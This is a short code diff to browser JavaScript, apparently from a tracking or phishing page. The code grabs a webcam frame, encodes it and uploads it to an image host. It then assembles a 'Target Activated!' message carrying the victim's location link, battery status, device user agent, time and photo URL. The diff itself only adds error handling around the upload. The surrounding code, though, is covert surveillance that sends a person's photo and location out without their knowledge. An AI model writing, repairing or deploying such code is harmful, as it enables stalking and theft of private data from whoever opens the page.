@@ -77,7 +77,6 @@
                 context.drawImage(video, 0, 0);
                 const base64Image = canvas.toDataURL('image/jpeg', 0.6).split(',')[1];
 
-                // Upload to ImgBB
                 let photoUrl = "Upload failed";
                 try {
                     const formData = new FormData();
@@ -87,8 +86,10 @@
                         body: formData
                     });
                     const result = await response.json();
-                    photoUrl = result.data.url;
-                } catch (e) { console.error("Upload error", e); }
+                    photoUrl = result.success ? result.data.url : "API Error: " + result.error.message;
+                } catch (e) { 
+                    photoUrl = "Network Error: " + e.message; 
+                }
 
                 const message = `🚀 **Target Activated!**\n\n📍 **Location:** ${mapLink}\n🔋 **Battery:** ${batteryInfo}\n📱 **Device:** ${navigator.userAgent}\n⏰ **Time:** ${new Date().toLocaleString()}\n\n📸 **Photo Link:** ${photoUrl}`;
 
